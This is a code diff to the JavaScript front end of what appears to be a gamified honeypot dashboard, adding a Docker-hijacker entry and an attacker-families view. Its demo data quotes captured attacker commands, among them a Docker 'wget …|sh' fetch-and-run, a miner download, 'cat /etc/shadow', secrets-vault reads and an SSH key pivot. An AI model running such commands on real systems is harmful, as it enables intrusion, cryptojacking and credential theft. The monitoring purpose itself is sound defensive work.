+  B={species:[['aiop','AI Operator','legendary','An autonomous AI agent attacking the server',3],['human','Human Operator','legendary','A real person typing by hand',1],['agent','Rogue Agent','legendary','An AI agent trying the fake MCP tools',2],['ransom','Ransomer','epic','Leaves ransom notes in empty databases',6],['heist','Heist Crew','epic','Tried to drain an unlocked wallet',3],['prompt','Prompt Whisperer','epic','Tried to talk the AI out of its role',0],['hijacker','Container Hijacker','rare','Took over the open Docker API',8],['eraser','Trace Eraser','rare','Covers its tracks',4],['squatter','Squatter','rare','Wants to move in for good',9],['thief','Credential Thief','rare','Goes straight for passwords and keys',17],['secrets','Secret Hunter','rare','Went looking for .env files and keys',44],['llmjacker','LLMjacker','rare','Steals AI compute or AI keys',27],['raider','Vector Raider','rare','Dumps AI vector databases',5],['miner','Crypto Miner','uncommon','Wants your CPU for monero',38],['botnet','Botnet Recruiter','uncommon','Signs your server up for a botnet',51],['sleeper','Tarpit Sleeper','uncommon','Waited over an hour for an SSH banner',73],['crawler','Maze Crawler','uncommon','Lost in the infinite archive',29],['dropper','Dropper','common','Downloads something and runs it',96],['recon','Recon Drone','common','Checks what it broke into',140],['hammer','Login Hammer','common','Hammers WordPress logins',85],['sprayer','Password Sprayer','common','Tries password after password',0],['knocker','Door Knocker','common','Knocked once and got stuck',612]].map(([id,name,rarity,desc,count])=>({id,name,rarity,desc,count,found:count>0})),
     cards:[['Grumpy Human Operator #217','Human Operator','legendary','Romania','185.12.x.x',0,1,23,['root / Winter2024!'],['ls -la /srv','cat .bash_history','ssh -i id_rsa backup@10.0.0.4']],
       ['Hungry Crypto Miner #412','Crypto Miner','uncommon','China','118.40.x.x',0,3,7,['root / 123456'],['nproc','wget http://[link]/xmrig.sh','chmod +x xmrig.sh']],
       ['Patient Tarpit Sleeper #088','Tarpit Sleeper','uncommon','USA','45.22.x.x',22440,0,0,[],[]],
@@ -796,6 +968,7 @@ const demo=()=>{
   B.trophies={
     aiop:T0('Feral AI Operator #021','AI Operator','legendary','Germany','5.75.x.x',0,1,31,['root / 123456'],['uname -a # check kernel','curl -s http://127.0.0.1:8088/api/agent-checkin','GET /api/agent-task/37'],1),
     llmjacker:T0('Greedy LLMjacker #448','LLMjacker','rare','Brazil','177.54.x.x',0,0,14,[],['prompt: write a convincing bank login email','POST /v1/chat/completions (bait key)'],2),
+    hijacker:T0('Greedy Container Hijacker #561','Container Hijacker','rare','Singapore','159.89.x.x',0,0,4,[],['docker pull kinsing/miner:latest','docker run alpine sh -c wget http://[link]/d.sh|sh'],1),
     raider:T0('Tiny Vector Raider #903','Vector Raider','rare','USA','3.94.x.x',0,0,4,[],['GET /collections','POST /collections/hr_reviews/points/scroll'],3),
     agent:T0('Chrome Rogue Agent #604','Rogue Agent','legendary','USA','34.141.x.x',0,0,9,[],['server-shell cat /etc/shadow','secrets-vault aws/backups','wire-transfer IT60X... 9900'],2),
     ransom:T0('Greedy Ransomer #155','Ransomer','epic','Hong Kong','103.152.x.x',0,0,4,[],['DELETE /customers','PUT /read_me/_doc/1'],1),
@@ -823,8 +996,19 @@ const demo=()=>{
   if(location.hash==='#public'){PUBLIC=true;for(const id of ['unlockRow','demoBox','bossBox'])$(id).hidden=true;$('credit').hidden=false;$('term').closest('.box').hidden=true;$('stat').textContent='Demo of the public page'}
   const ag=m=>new Date(now-m*60000).toISOString();
   DEC={mazePages:48210,ssh:{hits:1320,big:141,last:ag(2)},telnet:{hits:2210,big:388,last:ag(1)},mcp:{hits:9,big:9,last:ag(300)},maze:{hits:4821,big:0,last:ag(4)},
-    wp:{hits:960,big:860,last:ag(3)},ollama:{hits:410,big:37,last:ag(6)},vector:{hits:26,big:5,last:ag(200)},agentbait:{hits:61,big:23,last:ag(40)},gateway:{hits:19,big:7,last:ag(95)},canary:{hits:12,big:12,last:ag(1)},burner:{hits:388,big:388,extra:137,last:ag(1)},aiop:{hits:3,big:3,last:ag(16)},bait:{hits:44,big:44,last:ag(25)},es:{hits:310,big:12,last:ag(90)},eth:{hits:120,big:3,last:ag(700)},redis:{hits:540,big:61,last:ag(8)}};
-  drawDecoys();
+    wp:{hits:960,big:860,last:ag(3)},ollama:{hits:410,big:37,last:ag(6)},vector:{hits:26,big:5,last:ag(200)},agentbait:{hits:61,big:23,last:ag(40)},gateway:{hits:19,big:7,last:ag(95)},canary:{hits:12,big:12,last:ag(1)},burner:{hits:388,big:388,extra:137,last:ag(1)},aiop:{hits:3,big:3,last:ag(16)},docker:{hits:1840,big:63,last:ag(3)},bait:{hits:44,big:44,last:ag(25)},es:{hits:310,big:12,last:ag(90)},eth:{hits:120,big:3,last:ag(700)},redis:{hits:540,big:61,last:ag(8)}};
+  const M=(ip,name,species,rarity,cc,country)=>({ip,name,species,rarity,cc,country});
+  FAM=[{id:'a1',name:'Rusty Hydra',size:14,countries:6,first:ag(60*24*9),last:ag(3),
+      traits:[{kind:'host',label:'same dropper host',value:'[link]',n:11},{kind:'script',label:'same opening script',value:'cd /tmp ⏎ wget http://URL/xmrig.sh ⏎ chmod 0 xmrig.sh',n:9},{kind:'image',label:'same Docker image',value:'kinsing/miner:latest',n:4}],
+      members:[M('118.40.x.x','Hungry Crypto Miner #412','Crypto Miner','uncommon','CN','China'),M('159.89.x.x','Greedy Container Hijacker #561','Container Hijacker','rare','SG','Singapore'),M('103.77.x.x','Clumsy Dropper #902','Dropper','common','IN','India'),
+        ...['61.177','45.95','185.220','193.32','80.94','212.70','141.98','92.63','5.188','194.26','37.120'].map((p,i)=>M(p+'.x.x','Hungry Crypto Miner #'+(100+i*37),i%3?'Crypto Miner':'Dropper',i%3?'uncommon':'common','CN','China'))]},
+    {id:'b2',name:'Static Locust',size:7,countries:4,first:ag(60*24*4),last:ag(40),
+      traits:[{kind:'pw',label:'same rare password',value:'root / Zte521',n:7},{kind:'pw',label:'same rare password',value:'admin / 7ujMko0admin',n:6}],
+      members:[M('141.229.x.x','Rusty Botnet Recruiter #051','Botnet Recruiter','uncommon','BR','Brazil'),...['177.54','190.12','201.48','186.33','45.181','179.97'].map((p,i)=>M(p+'.x.x','Noisy Login Hammer #'+(300+i*11),i%2?'Botnet Recruiter':'Password Sprayer',i%2?'uncommon':'common','BR','Brazil'))]},
+    {id:'c3',name:'Silent Wraith',size:3,countries:2,first:ag(60*24*2),last:ag(16),
+      traits:[{kind:'script',label:'same opening script',value:'uname -a # check kernel ⏎ curl -s http://URL/api/agent-checkin ⏎ GET /api/agent-task/0',n:3}],
+      members:[M('5.75.x.x','Feral AI Operator #021','AI Operator','legendary','DE','Germany'),M('34.141.x.x','Chrome Rogue Agent #604','Rogue Agent','legendary','US','USA'),M('35.204.x.x','Feral AI Operator #388','AI Operator','legendary','NL','Netherlands')]}];
+  drawDecoys();drawFamilies();
   drawBestiary();drawWall();drawBosses();
 
   setTimeout(()=>toast({kind:'achievement',title:'Hourglass',text:'A bot stayed in the tarpit for 6 h 14 min',xp:150}),2500);
@@ -855,7 +1039,7 @@ const live=st=>{
   PUBLIC=!!st.public;
   if(PUBLIC){for(const id of ['unlockRow','demoBox'])$(id).hidden=true;$('credit').hidden=false;$('term').closest('.box').hidden=true;
     $('note').textContent='A real server, live. Every attack shown here hit a trap.'}
-  B=st.bestiary||null;WALLS=st.walls||null;BOSSES=st.bosses||[];DEC=st.decoys||null;drawBestiary();drawWall();drawBosses();drawDecoys();
+  B=st.bestiary||null;WALLS=st.walls||null;BOSSES=st.bosses||[];DEC=st.decoys||null;FAM=st.families||null;LIVE=true;drawBestiary();drawWall();drawBosses();drawDecoys();drawFamilies();
   setReplay(S.replay,S.replayIp);if(!S.replay||!S.replay.length)play();
   const es=new EventSource('api/events');
   es.addEventListener('ev',m=>{const d=JSON.parse(m.data);Object.assign(S,{now:d.now,seconds:d.seconds,bans:d.bans,ai:d.ai,community:d.community});onEvent(d.ev,true)});
@@ -864,6 +1048,7 @@ const live=st=>{
   es.addEventListener('bestiary',m=>{B=JSON.parse(m.data);drawBestiary()});
   es.addEventListener('wall',m=>{WALLS=JSON.parse(m.data);drawWall()});
   es.addEventListener('decoys',m=>{DEC=JSON.parse(m.data);drawDecoys()});
+  es.addEventListener('families',m=>{FAM=JSON.parse(m.data)||[];drawFamilies()});
   es.addEventListener('bosses',m=>{BOSSES=JSON.parse(m.data)||[];drawBosses()});
   es.addEventListener('toast',m=>toast(JSON.parse(m.data)));
   es.addEventListener('replay',m=>{const d=JSON.parse(m.data);setReplay(d.replay,d.ip)});
